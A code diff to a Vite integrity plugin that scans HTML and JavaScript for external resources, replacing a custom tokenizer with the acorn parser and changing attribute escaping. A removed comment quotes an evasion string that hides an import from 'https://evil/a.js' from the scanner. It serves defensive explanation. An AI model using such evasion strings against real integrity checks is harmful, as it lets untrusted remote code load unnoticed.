@@ -1,5 +1,6 @@
 import { lstat, readdir, readFile, realpath, writeFile } from "node:fs/promises"
 import { join, resolve, sep } from "node:path"
+import { parse, tokenizer, tokTypes, type Token } from "acorn"
 import type { Capability, EthAddress, IntegrityHash } from "@stax/core"
 import {
   computeSri,
@@ -78,14 +79,17 @@ function parseAttributes(raw: string): Map<string, string> {
   return attrs
 }
 
-function escapeAttr(val: string): string {
-  return val.replace(/&/g, "&amp;").replace(/"/g, "&quot;")
+function escapeAttr(name: string, val: string): string {
+  // Metadata already contains HTML source references. Preserve those while
+  // retaining literal serialization for the attributes used to pin resources.
+  const text = CRITICAL_HTML_ATTRS.has(name) ? val.replace(/&/g, "&amp;") : val
+  return text.replace(/"/g, "&quot;")
 }
 
 function formatTag(name: string, attrs: Map<string, string>): string {
   let out = `<${name}`
   for (const [k, v] of attrs) {
-    out += v === "" ? ` ${k}` : ` ${k}="${escapeAttr(v)}"`
+    out += v === "" ? ` ${k}` : ` ${k}="${escapeAttr(k, v)}"`
   }
   return `${out}>`
 }
@@ -163,14 +167,14 @@ function scanScriptAndLinkTags(html: string): ReadonlyArray<ScannedHtmlTag> {
     }
 
     const rest = html.slice(i + 1)
-    const match = /^(script|link)(?=[\s/>])/i.exec(rest)
+    const match = /^[a-z][^\t\n\f\r />]*/i.exec(rest)
     if (!match) {
       i++
       continue
     }
 
-    const tagName = match[1]!.toLowerCase() as "script" | "link"
-    const attrsStart = i + 1 + match[1]!.length
+    const tagName = match[0].toLowerCase()
+    const attrsStart = i + 1 + match[0].length
     let j = attrsStart
     let quote: '"' | "'" | null = null
     let closed = false
@@ -222,12 +226,16 @@ function scanScriptAndLinkTags(html: string): ReadonlyArray<ScannedHtmlTag> {
       throw new Error(`stax-integrity: malformed unclosed <${tagName}> start tag`)
     }
 
-    tags.push({
-      start: i,
-      end: j + 1,
-      tagName,
-      rawAttrs: html.slice(attrsStart, j),
-    })
+    // Scan every start tag to its end, even when only preserving it. A
+    // description or other quoted value can itself contain markup examples.
+    if (tagName === "script" || tagName === "link") {
+      tags.push({
+        start: i,
+        end: j + 1,
+        tagName,
+        rawAttrs: html.slice(attrsStart, j),
+      })
+    }
 
     i = j + 1
   }
@@ -307,248 +315,43 @@ interface JsToken {
   readonly value: string
 }
 
-const REGEX_PRECEDING_KEYWORDS = new Set([
-  "return",
-  "throw",
-  "case",
-  "typeof",
-  "void",
-  "delete",
-  "in",
-  "instanceof",
-  "of",
-  "await",
-  "yield",
-  "else",
-  "do",
-])
-
-/** Keywords whose parenthesized header is followed by a statement, where `/` starts a regex. */
-const CONTROL_HEADER_KEYWORDS = new Set(["if", "while", "for", "with"])
-
-const REGEX_PRECEDING_PUNCTS = new Set([
-  "=",
-  "(",
-  "[",
-  "{",
-  ",",
-  ";",
-  ":",
-  "!",
-  "?",
-  "&",
-  "|",
-  "^",
-  "~",
-  "+",
-  "-",
-  "*",
-  "%",
-  "<",
-  ">",
-])
-
-function decodeJsStringLiteral(raw: string): string {
-  let out = ""
-  for (let i = 0; i < raw.length; i++) {
-    const ch = raw[i]!
-    if (ch !== "\\" || i + 1 >= raw.length) {
-      out += ch
-      continue
-    }
-    const next = raw[i + 1]!
-    if (next === "x" && i + 3 < raw.length && /^[0-9a-fA-F]{2}$/.test(raw.slice(i + 2, i + 4))) {
-      out += String.fromCharCode(Number.parseInt(raw.slice(i + 2, i + 4), 16))
-      i += 3
-    } else if (next === "u" && raw[i + 2] === "{") {
-      const endBrace = raw.indexOf("}", i + 3)
-      if (endBrace > i + 3 && /^[0-9a-fA-F]+$/.test(raw.slice(i + 3, endBrace))) {
-        const cp = Number.parseInt(raw.slice(i + 3, endBrace), 16)
-        if (cp <= 0x10ffff) {
-          out += String.fromCodePoint(cp)
-          i = endBrace
-          continue
-        }
-      }
-      out += next
-      i++
-    } else if (
-      next === "u" &&
-      i + 5 < raw.length &&
-      /^[0-9a-fA-F]{4}$/.test(raw.slice(i + 2, i + 6))
-    ) {
-      out += String.fromCharCode(Number.parseInt(raw.slice(i + 2, i + 6), 16))
-      i += 5
-    } else if (next === "n") {
-      out += "\n"
-      i++
-    } else if (next === "r") {
-      out += "\r"
-      i++
-    } else if (next === "t") {
-      out += "\t"
-      i++
-    } else if (next === "\n") {
-      i++
-    } else if (next === "\r" && raw[i + 2] === "\n") {
-      i += 2
-    } else {
-      out += next
-      i++
-    }
-  }
-  return out
+// Acorn 8 exposes the decoded token value at runtime but omits it from Token's declarations.
+function tokenText(token: Token): string {
+  if ("value" in token && typeof token.value === "string") return token.value
+  throw new TypeError("Expected a decoded string or identifier")
 }
 
+/** Use parser context to distinguish division, regexps and template substitutions. */
 function tokenizeJs(source: string): ReadonlyArray<JsToken> {
-  const tokens: Array<JsToken> = []
-  const len = source.length
-  let i = 0
-
-  // `)` is ambiguous: after `f(x)` a slash divides, after `if (x)` it starts a regex literal.
-  // Track which open parens belong to a control-flow header so the closing paren can tell.
-  // Without this, `if (x) /'/; import "https://evil/a.js"; //'/` tokenizes the slash as a
-  // division, then reads `'/; import ... //'` as one string and hides the import.
-  const parenIsControlHeader: Array<boolean> = []
-  let lastCloseParenWasControlHeader = false
-
-  const canStartRegex = (): boolean => {
-    const prev = tokens[tokens.length - 1]
-    if (!prev) return true
-    if (prev.kind === "punct" && prev.value === ")") return lastCloseParenWasControlHeader
-    if (prev.kind === "punct") return REGEX_PRECEDING_PUNCTS.has(prev.value)
-    if (prev.kind === "ident") return REGEX_PRECEDING_KEYWORDS.has(prev.value)
-    return false
+  const options = { ecmaVersion: "latest", sourceType: "module" } as const
+  let raw: Token[] = []
+  try {
+    parse(source, { ...options, onToken: raw })
+  } catch (error) {
+    // The extractor also accepts incomplete snippets and non-module syntax. Use
+    // a fresh token stream for those. Lexical errors still propagate.
+    if (!(error instanceof SyntaxError)) throw error
+    raw = Array.from(tokenizer(source, options))
   }
-
-  while (i < len) {
-    const ch = source[i]!
-    // Whitespace
-    if (ch === " " || ch === "\t" || ch === "\n" || ch === "\r" || ch === "\f" || ch === "\v") {
-      i++
-      continue
-    }
-    // Line comment
-    if (ch === "/" && source[i + 1] === "/") {
+  const tokens: JsToken[] = []
+  for (let i = 0; i < raw.length; i++) {
+    const token = raw[i]!
+    const type = token.type
+    if (
+      type === tokTypes.backQuote &&
+      raw[i + 1]?.type === tokTypes.template &&
+      raw[i + 2]?.type === tokTypes.backQuote
+    ) {
+      tokens.push({ kind: "string", value: tokenText(raw[i + 1]!) })
       i += 2
-      while (i < len && source[i] !== "\n" && source[i] !== "\r") i++
-      continue
+    } else if (type === tokTypes.string) {
+      tokens.push({ kind: "string", value: tokenText(token) })
+    } else if (type === tokTypes.name || type === tokTypes._import || type === tokTypes._export) {
+      tokens.push({ kind: "ident", value: tokenText(token) })
+    } else {
+      tokens.push({ kind: "punct", value: type.label })
     }
-    // Block comment
-    if (ch === "/" && source[i + 1] === "*") {
-      const close = source.indexOf("*/", i + 2)
-      i = close < 0 ? len : close + 2
-      continue
-    }
-    // Regex literal
-    if (ch === "/" && canStartRegex()) {
-      i++
-      let inClass = false
-      while (i < len) {
-        const c = source[i]!
-        if (c === "\\") {
-          i += 2
-          continue
-        }
-        if (c === "[") {
-          inClass = true
-        } else if (c === "]") {
-          inClass = false
-        } else if (c === "/" && !inClass) {
-          i++
-          while (i < len && /[a-zA-Z]/.test(source[i]!)) i++
-          break
-        } else if (c === "\n" || c === "\r") {
-          break
-        }
-        i++
-      }
-      tokens.push({ kind: "punct", value: "/re/" })
-      continue
-    }
-    // Single or double quoted string
-    if (ch === '"' || ch === "'") {
-      const quote = ch
-      i++
-      const start = i
-      while (i < len) {
-        const c = source[i]!
-        if (c === "\\") {
-          i += 2
-          continue
-        }
-        if (c === quote) break
-        i++
-      }
-      tokens.push({ kind: "string", value: decodeJsStringLiteral(source.slice(start, i)) })
-      if (i < len) i++
-      continue
-    }
-    // Template literal
-    if (ch === "`") {
-      i++
-      const start = i
-      let hasExpr = false
-      let depth = 0
-      while (i < len) {
-        const c = source[i]!
-        if (c === "\\") {
-          i += 2
-          continue
-        }
-        if (c === "$" && source[i + 1] === "{") {
-          hasExpr = true
-          depth++
-          i += 2
-          continue
-        }
-        if (depth > 0) {
-          if (c === "{") depth++
-          else if (c === "}") depth--
-          i++
-          continue
-        }
-        if (c === "`") break
-        i++
-      }
-      if (!hasExpr) {
-        tokens.push({ kind: "string", value: decodeJsStringLiteral(source.slice(start, i)) })
-      } else {
-        tokens.push({ kind: "punct", value: "`tpl`" })
-      }
-      if (i < len) i++
-      continue
-    }
-    // Identifier / keyword
-    if (/[A-Za-z_$]/.test(ch)) {
-      const start = i
-      i++
-      while (i < len && /[A-Za-z0-9_$]/.test(source[i]!)) i++
-      tokens.push({ kind: "ident", value: source.slice(start, i) })
-      continue
-    }
-    // Numbers (consume so `.` in `1.5` isn't misread as property access)
-    if (/[0-9]/.test(ch)) {
-      i++
-      while (i < len && /[0-9a-zA-Z._]/.test(source[i]!)) i++
-      tokens.push({ kind: "punct", value: "num" })
-      continue
-    }
-    // Punctuation
-    if (ch === "(") {
-      const before = tokens[tokens.length - 1]
-      const beforeBefore = tokens[tokens.length - 2]
-      const isMemberName = beforeBefore?.kind === "punct" && beforeBefore.value === "."
-      parenIsControlHeader.push(
-        before?.kind === "ident" && CONTROL_HEADER_KEYWORDS.has(before.value) && !isMemberName,
-      )
-    } else if (ch === ")") {
-      lastCloseParenWasControlHeader = parenIsControlHeader.pop() ?? false
-    }
-    tokens.push({ kind: "punct", value: ch })
-    i++
   }
-
   return tokens
 }
 
@@ -770,6 +573,7 @@ export interface MinimalVitePlugin {
     readonly build: { readonly outDir: string }
   }) => void
   readonly buildEnd: (error?: Error) => void
+  readonly renderError: (error: Error) => void
   readonly closeBundle: () => Promise<void>
 }
 
@@ -793,6 +597,9 @@ export function staxIntegrityVitePlugin(options: StaxIntegrityPluginOptions): Mi
     },
     buildEnd(error) {
       buildFailed = error !== undefined
+    },
+    renderError() {
+      buildFailed = true
     },
     async closeBundle() {
       if (!resolvedConfig || resolvedConfig.command !== "build" || buildFailed) return
